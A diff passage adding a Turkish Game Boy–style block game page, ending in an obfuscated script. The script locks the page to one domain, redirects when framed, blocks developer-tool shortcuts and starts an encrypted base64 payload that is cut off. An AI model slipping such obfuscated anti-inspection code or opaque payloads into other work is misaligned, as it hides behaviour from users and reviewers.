+                    <span class="opt-left">🏆 REKOR TABELASI</span>
+                    <span class="opt-badge" id="optPlaqueVal">AÇIK</span>
+                  </button>
+                  <button type="button" class="opt-item" data-opt="pure1989">
+                    <span class="opt-left">🕹 1989 SAF MOD</span>
+                    <span class="opt-badge" id="optPure1989Val">MODERN</span>
+                  </button>
+                  <button type="button" class="opt-item" data-opt="theme">
+                    <span class="opt-left">🎨 TEMA</span>
+                    <span class="opt-badge" id="optThemeVal">1989 ▸</span>
+                  </button>
+                  <button type="button" class="opt-item" data-opt="reset">
+                    <span class="opt-left">🗑 REKOR SIFIRLA</span>
+                    <span class="opt-badge">ŞİFRELİ ▸</span>
+                  </button>
+                </div>
+                <button type="button" class="start-btn" id="optCloseBtn">TAMAM / DEVAM</button>
+              </div>
+
+              
+              <div class="options-view hidden" id="optionsResetView">
+                <h1>REKOR SIFIRLA</h1>
+                <div class="subtitle">6 HANELİ ŞİFREYİ GİRİN</div>
+                <input type="password" inputmode="numeric" maxlength="6" class="retro-input" id="resetPassInput" placeholder="ŞİFRE" autocomplete="off">
+                <div class="retro-msg" id="resetPassMsg"></div>
+                <div class="overlay-actions">
+                  <button type="button" class="start-btn" id="resetConfirmBtn">SIFIRLA</button>
+                  <button type="button" class="start-btn secondary" id="resetBackBtn">◄ GERİ</button>
+                </div>
+              </div>
+
+              
+              <div class="options-view hidden" id="optionsThemeView">
+                <h1>TEMA SEÇ</h1>
+                <div class="subtitle">B / ESC İLE GERİ DÖN</div>
+                <div class="options-list" id="themeOptionsList">
+                  <button type="button" class="opt-item selected" data-theme="wood">
+                    <span class="opt-left">
+                      <span class="swatch" style="background:linear-gradient(135deg,#e8a24a 35%,#9a521e 70%,#341404 100%)"></span>
+                      Ağaç Oyma
+                    </span>
+                    <span class="opt-badge" data-badge="wood">SEÇİLİ</span>
+                  </button>
+                  <button type="button" class="opt-item" data-theme="classic">
+                    <span class="opt-left">
+                      <span class="swatch" style="background:linear-gradient(135deg,#8ea81b 50%,#143b1e 50%)"></span>
+                      1989 Klasik
+                    </span>
+                    <span class="opt-badge" data-badge="classic">🔒 ŞİFRELİ</span>
+                  </button>
+                </div>
+              </div>
+
+              
+              <div class="options-view hidden" id="optionsThemePassView">
+                <h1>1989 KLASİK</h1>
+                <div class="subtitle">KİLİDİ AÇMAK İÇİN ŞİFRE GİRİN</div>
+                <input type="password" inputmode="numeric" maxlength="6" class="retro-input" id="themePassInput" placeholder="ŞİFRE" autocomplete="off">
+                <div class="retro-msg" id="themePassMsg"></div>
+                <div class="overlay-actions">
+                  <button type="button" class="start-btn" id="themePassConfirmBtn">KİLİDİ AÇ</button>
+                  <button type="button" class="start-btn secondary" id="themePassBackBtn">◄ GERİ</button>
+                </div>
+              </div>
+
+            </div>
+
+                        
+            <div class="overlay hidden" id="mpOverlay">
+              
+              <div class="options-view" id="mpMenuView">
+                <h1>2P VS LINK</h1>
+                <div class="subtitle">←→↑↓ SEÇ • B / ESC İLE GERİ</div>
+                <div class="mp-mini-lbl">OYUNCU ADIN</div>
+                <input type="text" maxlength="8" class="retro-input" id="mpNameInput" value="SECOVVV" placeholder="ADIN" autocomplete="off">
+                <div class="mp-row">
+                  <button type="button" class="start-btn" id="mpCreateBtn" style="flex:1;">ODA KUR</button>
+                  <button type="button" class="start-btn secondary" id="mpLvlCycleBtn" title="Başlangıç Seviyesi">LVL: 0</button>
+                </div>
+                <div class="mp-row">
+                  <input type="text" inputmode="numeric" maxlength="4" class="retro-input" id="mpJoinCodeInput" placeholder="ODA KODU" autocomplete="off">
+                  <button type="button" class="start-btn" id="mpJoinBtn">KATIL</button>
+                </div>
+                <div class="retro-msg" id="mpMenuMsg"></div>
+              </div>
+
+              
+              <div class="options-view hidden" id="mpWaitView">
+                <h1>ODA HAZIR</h1>
+                <div class="subtitle" id="mpWaitRoleLbl">KODU ARKADAŞINA GÖNDER</div>
+                <div class="mp-room-code" id="mpRoomCodeDisplay">0000</div>
+                <div class="retro-msg" id="mpWaitStatus">RAKİP BEKLENİYOR...</div>
+                <div class="overlay-actions">
+                  <button type="button" class="start-btn hidden" id="mpStartMatchBtn">MAÇI BAŞLAT!</button>
+                  <button type="button" class="start-btn secondary" id="mpLeaveBtn">ODADAN ÇIK</button>
+                </div>
+              </div>
+            </div>
+
+          </div>
+        </div>
+      </div>
+
+      
+      <div class="brand-row" id="brandLogo">
+        <span class="brand-nintendo">Nintendo</span>
+        <span class="brand-gameboy">GAME BOY</span>
+        <span class="brand-tm">TM</span>
+        <div class="brand-wood-secovvv" aria-label="SECOVVV">
+          <span class="wood-carve-rule left" aria-hidden="true"></span>
+          <svg class="wood-secovvv-svg" viewBox="0 0 210 34" aria-hidden="true">
+            <defs>
+              
+              <linearGradient id="carvedTextFill" x1="0" y1="0" x2="0" y2="1">
+                <stop offset="0%" stop-color="#110601"/>
+                <stop offset="45%" stop-color="#261206"/>
+                <stop offset="100%" stop-color="#3c200d"/>
+              </linearGradient>
+              
+              <filter id="trueWoodCarve" x="-8%" y="-15%" width="116%" height="135%">
+                <feComponentTransfer in="SourceAlpha" result="invAlpha">
+                  <feFuncA type="table" tableValues="1 0"/>
+                </feComponentTransfer>
+                <feGaussianBlur in="invAlpha" stdDeviation="1.35" result="blurInv"/>
+                <feOffset in="blurInv" dx="0.6" dy="1.8" result="offsetInv"/>
+                <feComposite in="offsetInv" in2="SourceAlpha" operator="in" result="innerShadowMask"/>
+                <feFlood flood-color="#070200" flood-opacity="0.92" result="shadowColor"/>
+                <feComposite in="shadowColor" in2="innerShadowMask" operator="in" result="innerShadow"/>
+                <feMerge>
+                  <feMergeNode in="SourceGraphic"/>
+                  <feMergeNode in="innerShadow"/>
+                </feMerge>
+              </filter>
+            </defs>
+            
+            <text x="105.9" y="26.4" text-anchor="middle"
+              font-family="Georgia, 'Palatino Linotype', 'Times New Roman', serif"
+              font-size="25.5" font-weight="900" letter-spacing="4.2"
+              fill="#f3c992" opacity="0.46">SECOVVV</text>
+            
+            <text x="104.5" y="24.5" text-anchor="middle"
+              font-family="Georgia, 'Palatino Linotype', 'Times New Roman', serif"
+              font-size="25.5" font-weight="900" letter-spacing="4.2"
+              fill="#0c0401" opacity="0.62">SECOVVV</text>
+            
+            <text x="105" y="25.2" text-anchor="middle"
+              font-family="Georgia, 'Palatino Linotype', 'Times New Roman', serif"
+              font-size="25.5" font-weight="900" letter-spacing="4.2"
+              fill="url(#carvedTextFill)" stroke="#120601" stroke-width="0.55"
+              filter="url(#trueWoodCarve)">SECOVVV</text>
+          </svg>
+          <span class="wood-carve-rule right" aria-hidden="true"></span>
+        </div>
+      </div>
+
+      
+      <div class="controls-area">
+        <div class="dpad-well">
+          <div class="dpad">
+            <div></div>
+            <button id="btnUp" title="Yukarı / Döndür (↑ / W)" aria-label="Yukarı"></button>
+            <div></div>
+            <button id="btnLeft" title="Sol (← / A)" aria-label="Sol"></button>
+            <div class="center-dot" aria-hidden="true"></div>
+            <button id="btnRight" title="Sağ (→ / D)" aria-label="Sağ"></button>
+            <div></div>
+            <button id="btnDown" title="Aşağı / Yumuşak İniş (↓ / S)" aria-label="Aşağı"></button>
+            <div></div>
+          </div>
+        </div>
+
+        <div class="ab-bay-wrap">
+          <div class="ab-bay">
+            <button class="ab-btn" id="btnB" title="Geri / Sola Döndür (Z / Q)" aria-label="B">B</button>
+            <button class="ab-btn" id="btnA" title="Onayla / Sağa Döndür (X / E)" aria-label="A">A</button>
+          </div>
+          <div class="ab-labels-row" id="abLabels">
+            <span>B</span>
+            <span>A</span>
+          </div>
+        </div>
+      </div>
+
+      
+      <div class="pill-controls">
+        <div class="pill-wrap">
+          <div class="pill-well">
+            <button class="pill-btn" id="btnSelect" title="Ayarlar & Temalar (Shift)" aria-label="Select"></button>
+          </div>
+          <span id="lblSelect">SELECT</span>
+        </div>
+        <div class="pill-wrap">
+          <div class="pill-well">
+            <button class="pill-btn" id="btnStart" title="Başla / Duraklat (Enter / P)" aria-label="Start"></button>
+          </div>
+          <span id="lblStart">START</span>
+        </div>
+      </div>
+
+      
+      <div class="bottom-details">
+        <div class="phones-mark" aria-hidden="true">
+          <div class="phones-pill">🎧 PHONES</div>
+          <div class="phones-notches"><i></i><i></i><i></i></div>
+        </div>
+        <div class="speaker-grille" aria-hidden="true">
+          <div class="speaker-slot"></div>
+          <div class="speaker-slot"></div>
+          <div class="speaker-slot"></div>
+          <div class="speaker-slot"></div>
+          <div class="speaker-slot"></div>
+          <div class="speaker-slot"></div>
+          <svg class="wood-speaker-holes" viewBox="0 0 92 64" aria-hidden="true">
+            <g fill="rgba(242, 198, 146, 0.36)">
+              <circle cx="34.5" cy="12.85" r="2.5500000000000003"/>
+              <circle cx="46.0" cy="12.85" r="2.5500000000000003"/>
+              <circle cx="57.5" cy="12.85" r="2.5500000000000003"/>
+              <circle cx="23.0" cy="22.85" r="2.85"/>
+              <circle cx="34.5" cy="22.85" r="2.85"/>
+              <circle cx="46.0" cy="22.85" r="2.85"/>
+              <circle cx="57.5" cy="22.85" r="2.85"/>
+              <circle cx="69.0" cy="22.85" r="2.85"/>
+              <circle cx="11.5" cy="32.85" r="3.15"/>
+              <circle cx="23.0" cy="32.85" r="3.15"/>
+              <circle cx="34.5" cy="32.85" r="3.15"/>
+              <circle cx="46.0" cy="32.85" r="3.15"/>
+              <circle cx="57.5" cy="32.85" r="3.15"/>
+              <circle cx="69.0" cy="32.85" r="3.15"/>
+              <circle cx="80.5" cy="32.85" r="3.15"/>
+              <circle cx="23.0" cy="42.85" r="2.85"/>
+              <circle cx="34.5" cy="42.85" r="2.85"/>
+              <circle cx="46.0" cy="42.85" r="2.85"/>
+              <circle cx="57.5" cy="42.85" r="2.85"/>
+              <circle cx="69.0" cy="42.85" r="2.85"/>
+              <circle cx="34.5" cy="52.85" r="2.5500000000000003"/>
+              <circle cx="46.0" cy="52.85" r="2.5500000000000003"/>
+              <circle cx="57.5" cy="52.85" r="2.5500000000000003"/>
+            </g>
+            <g fill="#140802">
+              <circle cx="34.5" cy="12" r="2.2"/>
+              <circle cx="46.0" cy="12" r="2.2"/>
+              <circle cx="57.5" cy="12" r="2.2"/>
+              <circle cx="23.0" cy="22" r="2.5"/>
+              <circle cx="34.5" cy="22" r="2.5"/>
+              <circle cx="46.0" cy="22" r="2.5"/>
+              <circle cx="57.5" cy="22" r="2.5"/>
+              <circle cx="69.0" cy="22" r="2.5"/>
+              <circle cx="11.5" cy="32" r="2.8"/>
+              <circle cx="23.0" cy="32" r="2.8"/>
+              <circle cx="34.5" cy="32" r="2.8"/>
+              <circle cx="46.0" cy="32" r="2.8"/>
+              <circle cx="57.5" cy="32" r="2.8"/>
+              <circle cx="69.0" cy="32" r="2.8"/>
+              <circle cx="80.5" cy="32" r="2.8"/>
+              <circle cx="23.0" cy="42" r="2.5"/>
+              <circle cx="34.5" cy="42" r="2.5"/>
+              <circle cx="46.0" cy="42" r="2.5"/>
+              <circle cx="57.5" cy="42" r="2.5"/>
+              <circle cx="69.0" cy="42" r="2.5"/>
+              <circle cx="34.5" cy="52" r="2.2"/>
+              <circle cx="46.0" cy="52" r="2.2"/>
+              <circle cx="57.5" cy="52" r="2.2"/>
+            </g>
+          </svg>
+        </div>
+      </div>
+
+    </div>
+
+    
+    <div class="side-vol-zone left" id="sideSfxZone" title="Efekt Sesi (Yukarı: Artır / Aşağı: Kıs)">
+      <div class="vol-pct-badge" id="sfxPctBadge">🔊 100%</div>
+      <div class="embossed-vol-pill" id="sfxPill">
+        <span class="vol-sign">▲</span>
+        <div class="vol-track" id="sfxTrack">
+          <div class="vol-fill" id="sfxFill"></div>
+          <div class="vol-thumb" id="sfxThumb"></div>
+        </div>
+        <span class="vol-sign">▼</span>
+      </div>
+    </div>
+
+    
+    <div class="side-vol-zone" id="sideVolZone" title="Oyun Müziği Sesi (Yukarı: Artır / Aşağı: Kıs)">
+      <div class="vol-pct-badge" id="volPctBadge">♪ 20%</div>
+      <div class="embossed-vol-pill" id="volPill">
+        <span class="vol-sign">▲</span>
+        <div class="vol-track" id="volTrack">
+          <div class="vol-fill" id="volFill"></div>
+          <div class="vol-thumb" id="volThumb"></div>
+        </div>
+        <span class="vol-sign">▼</span>
+      </div>
+    </div>
+  </div>
+
+  
+  <div class="keys-help">
+    <strong>Başlat:</strong> Sol üstteki <kbd>◄ OFF • ON ►</kbd> tuşuna tıkla &nbsp;•&nbsp;
+    <strong>Ayarlar &amp; Temalar:</strong> <kbd>SELECT</kbd> / <kbd>Shift</kbd><br>
+    <strong>PC Klavye:</strong>
+    <kbd>←</kbd><kbd>→</kbd>/<kbd>A</kbd><kbd>D</kbd> Hareket &nbsp;•&nbsp;
+    <kbd>↓</kbd>/<kbd>S</kbd> İniş &nbsp;•&nbsp;
+    <kbd>↑</kbd>/<kbd>W</kbd>/<kbd>X</kbd> Döndür &nbsp;•&nbsp;
+    <kbd>Z</kbd>/<kbd>Q</kbd> Sola &nbsp;•&nbsp;
+    <kbd>Space</kbd> Sert İniş &nbsp;•&nbsp;
+    <kbd>P</kbd>/<kbd>Esc</kbd> Duraklat &nbsp;•&nbsp;
+    <kbd>H</kbd> ♥+10
+  </div>
+
+
+<script>
+(function(){
+  var _d=function(a){return String.fromCharCode.apply(null,a.map(function(c){return c^73}))};
+  var _h=_d([58, 44, 42, 38, 63, 63, 63, 103, 46, 32, 61, 33, 60, 43, 103, 32, 38]);
+  var _r=_d([33, 61, 61, 57, 58, 115, 102, 102, 58, 44, 42, 38, 63, 63, 63, 103, 46, 32, 61, 33, 60, 43, 103, 32, 38, 102, 36, 40, 61, 59, 32, 58, 103, 33, 61, 36, 37]);
+  var _kill=function(){
+    try{document.documentElement.innerHTML="";}catch(_e){}
+    try{if(window.top!==window.self)window.top.location.replace(_r);}catch(_e){}
+    try{window.location.replace(_r);}catch(_e){window.location.href=_r;}
+  };
+  var _inFrame=false;
+  try{_inFrame=(window.top!==window.self);}catch(_e){_inFrame=true;}
+  if(_inFrame){_kill();return;}
+  var _c=(window.location&&window.location.hostname?window.location.hostname:"").toLowerCase();
+  var _pr=(window.location&&window.location.protocol?window.location.protocol:"").toLowerCase();
+  if(_c!==_h||(_pr!=="https:"&&_pr!=="http:")){_kill();return;}
+  document.addEventListener("contextmenu",function(e){
+    if(e.target&&/^(INPUT|TEXTAREA)$/.test(e.target.tagName))return;
+    e.preventDefault();
+  },true);
+  document.addEventListener("keydown",function(e){
+    var k=(e.key||"").toUpperCase();
+    var cs=e.ctrlKey&&e.shiftKey;
+    if(k==="F12"||(cs&&(k==="I"||k==="J"||k==="C"||k==="K"))||(e.ctrlKey&&!e.altKey&&(k==="U"||k==="S"))){
+      e.preventDefault();e.stopPropagation();return false;
+    }
+  },true);
+  try{
+    console.clear();
+    console.log("%cDUR! %cSECOVVV TELIF HAKKI KORUMASI","color:#ff2a4b;font-size:28px;font-weight:900;","color:#00f0ff;font-size:18px;font-weight:800;");
+    console.log("%cBu sayfanin kaynak kodlari sifrelenmis ve "+_h+" alan adina kilitlenmistir. Izinsiz kopyalanmasi yasaktir.","color:#cbd5e1;font-size:13px;");
+  }catch(_e){}
+  if(false){
+    setInterval(function(){
+      var _t0=performance.now();
+      (function(){return false;}["constructor"]("debugger")());
+      if(performance.now()-_t0>120){_kill();}
+    },2500);
+  }
+  var _p=atob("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